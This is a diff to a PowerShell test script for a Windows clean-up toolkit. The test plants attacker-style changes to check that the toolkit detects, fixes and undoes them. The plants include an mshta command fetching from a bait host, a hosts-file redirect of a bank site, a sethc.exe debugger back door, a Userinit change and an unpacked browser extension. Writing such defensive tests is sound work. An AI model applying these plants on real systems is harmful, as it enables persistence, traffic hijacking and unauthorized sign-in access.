@@ -23,7 +23,7 @@ $cmd = 'ms' + 'hta.exe ht' + 'tps://bait.example.test/x'
 # Plant. Each: name -> what the finding says, should it be ticked, how it looks while planted (True) and put right (False)
 # ---------------------------------------------------------------------------
 $plants = [ordered]@{}
-$plant = { param($name, $finding, $ticked, $there) $plants[$name] = [pscustomobject]@{ Finding = $finding; Ticked = $ticked; There = $there }; Write-Host "  planted: $name" }
+$plant = { param($name, $finding, $ticked, $there, $final = $false) $plants[$name] = [pscustomobject]@{ Finding = $finding; Ticked = $ticked; There = $there; Final = $final }; Write-Host "  planted: $name" }
 
 $hosts = "$env:SystemRoot\System32\drivers\etc\hosts"
 [IO.File]::AppendAllText($hosts, "`r`n0.0.0.0 ads.tracker.example.com`r`n0.0.0.0 update.microsoft.com`r`n203.0.113.7 www.example-bank.com # x`r`n")
@@ -49,8 +49,11 @@ New-Service -Name RmmtkHelper -BinaryPathName "$env:SystemRoot\System32\cmd.exe 
 & $plant 'service' 'Service added.*RmmtkHelper' $true { (Get-Service RmmtkHelper).StartType -eq 'Automatic' }
 
 $ifeo = 'HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\sethc.exe'
-& $set $ifeo Debugger "$env:SystemRoot\System32\cmd.exe"
-& $plant 'sign-in back door' 'Starting sethc\.exe runs something else' $true { [bool](& $get $ifeo Debugger) }
+# Virus protection ends whoever plants this one, so only where it is off
+if ($defenderOff) {
+    & $set $ifeo Debugger "$env:SystemRoot\System32\cmd.exe"
+    & $plant 'sign-in back door' 'Starting sethc\.exe runs something else' $true { [bool](& $get $ifeo Debugger) } $true
+}
 $logon = 'HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon'; $userinit = & $get $logon Userinit
 & $set $logon Userinit "$userinit C:\Users\Public\nothing-here.exe,"
 & $plant 'sign-in setting' 'sign-in setting Userinit was changed' $true { (& $get $logon Userinit) -match 'nothing-here' }
@@ -97,6 +100,12 @@ Set-Content -LiteralPath $bait -Stream Zone.Identifier -Value '[ZoneTransfer]', 
 $mru = "$hku\$cv\Explorer\RunMRU"
 & $set $mru a "$(Get-Content (Join-Path $PSScriptRoot 'samples\clickfix-command.txt') -TotalCount 1)\1"; & $set $mru b 'notepad\1'; & $set $mru MRUList 'ab'
 
+# Browser profiles: an extension loaded from a folder, a site that may send notifications, an unsigned Firefox extension
+$chrome = "$env:LOCALAPPDATA\Google\Chrome\User Data\Default"; $ff = "$env:APPDATA\Mozilla\Firefox\Profiles\abc.default-release"; $extDir = 'C:\Users\Public\rmmtk-ext'
+New-Item -ItemType Directory $chrome, $ff, "$extDir\_locales\en" -Force | Out-Null
+Copy-Item (Join-Path $PSScriptRoot 'samples\chrome-preferences.json') "$chrome\Secure Preferences"; Copy-Item (Join-Path $PSScriptRoot 'samples\firefox-extensions.json') "$ff\extensions.json"
+'{"name":"__MSG_title__","version":"1","manifest_version":3,"default_locale":"en"}' | Set-Content "$extDir\manifest.json"; '{"title":{"message":"Search Helper"}}' | Set-Content "$extDir\_locales\en\messages.json"
+
 # A user who isn't signed in
 $otherSid = ''
 try {
@@ -113,14 +122,14 @@ try {
         $t = "$(& reg.exe query "HKU\rmmtk-look\$cv\Internet Settings" /v ProxyEnable)"; & reg.exe unload HKU\rmmtk-look *> $null; $t -match '0x1\b' }
 } catch { Write-Host "  second user: $($_.Exception.Message)" }
 
-$state = { param([bool]$Want, [string]$When) foreach ($n in $plants.Keys) { $is = try { [bool](& $plants[$n].There) } catch { Write-Host "  ${n}: $($_.Exception.Message)"; -not $Want }; if ($is -ne $Want) { Write-Host "  $n is $(if ($is) { 'there' } else { 'gone' })"; "$n" } } }
+$state = { param([bool]$Want, [switch]$Undone) foreach ($n in $plants.Keys) { if ($Undone -and $plants[$n].Final) { continue }; $is = try { [bool](& $plants[$n].There) } catch { Write-Host "  ${n}: $($_.Exception.Message)"; -not $Want }; if ($is -ne $Want) { Write-Host "  $n is $(if ($is) { 'there' } else { 'gone' })"; "$n" } } }
 $log = { param($run) $run.Text | Where-Object { $_ -match '\[(ERROR|WARN|ACTION|OK) *\]|FullyQ|FAILED|^At |cannot' } | ForEach-Object { Write-Host "  $_" } }
 Check (-not @(& $state $true)) "planted $($plants.Count) things"
 
 # ---------------------------------------------------------------------------
 # Scan
 # ---------------------------------------------------------------------------
-$t = Invoke-Toolkit 'RMM-Triage.ps1' ''
+$t = Invoke-Toolkit 'RMM-Triage.ps1' '-IncludeBrowser'
 $t.Text | Where-Object { $_ -match 'Read in|FullyQ|^At |not |cannot' } | Select-Object -First 40 | ForEach-Object { Write-Host "  $_" }
 Check ($t.Errors -eq 0 -and $t.Exit -eq 2) "scan: no PowerShell errors, exit $($t.Exit)"
 $ids = [ordered]@{}
@@ -132,6 +141,8 @@ foreach ($n in $plants.Keys) {
 $typed = @($t.Result.Findings | Where-Object { $_.Category -eq 'Typed command' })
 Check ($typed.Count -eq 1 -and $typed[0].Severity -eq 'High' -and $typed[0].Title -match 'Run box \d{4}-') "scan: pasted command found, with its time ($(@($typed | ForEach-Object { $_.Title }) -join ' / '))"
 Check (@($t.Result.Findings | Where-Object { $_.Title -match 'ads\.tracker' }).Count -eq 0 -and @($t.Result.Findings | Where-Object { $_.Title -match 'hosts file blocks 1 other site' }).Count -eq 1) 'scan: ad blocker lines are only mentioned'
+$web = @($t.Result.Findings | Where-Object { $_.Category -eq 'Browser' } | ForEach-Object { "$($_.Severity) $($_.Title)" }); $web | ForEach-Object { Write-Host "  $_" }
+Check ("$web" -match 'Medium Chrome extension from outside the store: Search Helper' -and "$web" -match 'Medium Firefox extension from outside the store: PDF Helper' -and "$web" -match 'notifications: https://alerts\.example\.test') 'scan: browser extensions and notifications'
 $t.Result.Story | ForEach-Object { Write-Host "  STORY $_" }
 Check ("$($t.Result.Story)" -match 'Invitation_Card\.pdf\.exe was downloaded from bait\.example\.test' -and "$($t.Result.Story)" -match 'suspicious command was entered in the Run box') 'scan: tells how it started'
 $extra = @($t.Result.Findings | Where-Object { $_.Fix -and $_.Fix.On -and $_.Fix.Kind -ne 'Defender' -and @($ids.Values) -notcontains $_.Fix.Id })
@@ -166,8 +177,10 @@ Check ($v.Exit -eq 0 -and $v.Result.Verdict -eq 'Green' -and @($v.Result.Targets
 $u = Invoke-Toolkit 'RMM-Fix.ps1' '-Undo -WhatIf'
 Check ($u.Exit -eq 0 -and -not @(& $state $false)) 'undo preview: changed nothing'
 $u = Invoke-Toolkit 'RMM-Fix.ps1' '-Undo -Force'; $u.Text | ForEach-Object { Write-Host "  $_" }
-Check ($u.Exit -eq 0 -and $u.Errors -eq 0 -and @($u.Result.Targets).Count -eq $ids.Count) 'undo: clean result'
-Check (-not @(& $state $true)) 'undo: everything is as it was'
+$final = @($plants.Values | Where-Object Final).Count
+Check ($u.Exit -eq 0 -and $u.Errors -eq 0 -and @($u.Result.Targets).Count -eq $ids.Count - $final) 'undo: clean result'
+Check (-not @(& $state $true -Undone)) 'undo: everything is as it was'
+Check (-not @($plants.Values | Where-Object { $_.Final -and (& $_.There) }).Count) 'undo: the sign-in back door stays closed'
 Check ((@([IO.File]::ReadAllLines($hosts) | Where-Object { $_ } | Sort-Object) -join "`n") -eq (@($hostsBefore -split '\r?\n' | Where-Object { $_ } | Sort-Object) -join "`n")) 'undo: hosts file has every line again'
 $back = (Get-ScheduledTask 'Rmmtk Update').Triggers[0].StartBoundary
 Check ($back -match 'T03:07') "undo: the task keeps its schedule ($back)"
@@ -175,13 +188,13 @@ Check ((Get-Item $hide -Force).Attributes -match 'Hidden' -and (Get-Item $bait).
 $u = Invoke-Toolkit 'RMM-Fix.ps1' '-Undo -Force'
 Check ($u.Exit -eq 14) 'undo: only once'
 $v = Invoke-Toolkit 'RMM-Fix.ps1' "-VerifyOnly -Id $all"
-Check ($v.Exit -eq 1 -and @($v.Result.Findings | Where-Object Category -eq 'Remaining').Count -eq $ids.Count) "verify: notices that they are back ($(@($v.Result.Findings | Where-Object Category -eq 'Remaining').Count) of $($ids.Count))"
+Check ($v.Exit -eq 1 -and @($v.Result.Findings | Where-Object Category -eq 'Remaining').Count -eq $ids.Count - $final) "verify: notices that they are back ($(@($v.Result.Findings | Where-Object Category -eq 'Remaining').Count) of $($ids.Count - $final))"
 
 # ---------------------------------------------------------------------------
 # Things that must not work
 # ---------------------------------------------------------------------------
 $x = Invoke-Toolkit 'RMM-Fix.ps1' '-Id fix:000000000000,notanid -Force'; & $log $x
-Check ($x.Exit -eq 0 -and "$($x.Text)" -match 'changed since the scan' -and -not @(& $state $true)) 'an id that fits nothing changes nothing'
+Check ($x.Exit -eq 0 -and "$($x.Text)" -match 'changed since the scan' -and -not @(& $state $true -Undone)) 'an id that fits nothing changes nothing'
 # Somebody rewrites the scan's report to have a file deleted that the scan never named
 $victim = "$env:USERPROFILE\Documents\letter.docx"; New-Item -ItemType Directory (Split-Path $victim) -Force | Out-Null; 'keep' | Set-Content $victim
 Import-Module (Join-Path $root 'lib\RMMToolkit.Common.psm1') -DisableNameChecking
@@ -203,7 +216,7 @@ Check ($u.Exit -eq 14 -and -not (& $plants['Task Manager blocked'].There)) 'undo
 # Once more through the window
 # ---------------------------------------------------------------------------
 $ui = Join-Path $env:TEMP 'rmmtk-fixwindow'; Remove-Item $ui -Recurse -Force -ErrorAction SilentlyContinue
-$n = @($plants.Values | Where-Object Ticked).Count + [int]$defenderOff
+$n = @($plants.Values | Where-Object { $_.Ticked -and -not $_.Final }).Count + [int]$defenderOff
 Use-Window $ui {
     [void](& $wait 'Scan this PC' 20); & $click 'BtnMain'
     $title = & $wait 'Settings to put right' 180
@@ -217,11 +230,11 @@ Use-Window $ui {
     & $click 'BtnAlso'
     $title = & $wait 'is fixed|still there' 90
     Check ($title -match 'is fixed') "window: verified ($title)"
-    $wrong = @($plants.Keys | Where-Object { [bool](& $plants[$_].There) -eq $plants[$_].Ticked })
+    $wrong = @($plants.Keys | Where-Object { -not $plants[$_].Final } | Where-Object { [bool](& $plants[$_].There) -eq $plants[$_].Ticked })
     Check ($wrong.Count -eq 0) "window: only the ticked ones were touched ($($wrong -join ', '))"
     & $click 'BtnUndo'; [void](& $answer 1)
     $title = & $wait 'Action needed|Check with' 90
-    Check (-not @(& $state $true)) "window: undone again ($title)"
+    Check (-not @(& $state $true -Undone)) "window: undone again ($title)"
 }
 if ($dns -and $byHand -eq '') { Set-DnsClientServerAddress -InterfaceIndex $nic.InterfaceIndex -ResetServerAddresses }
 Complete-Test
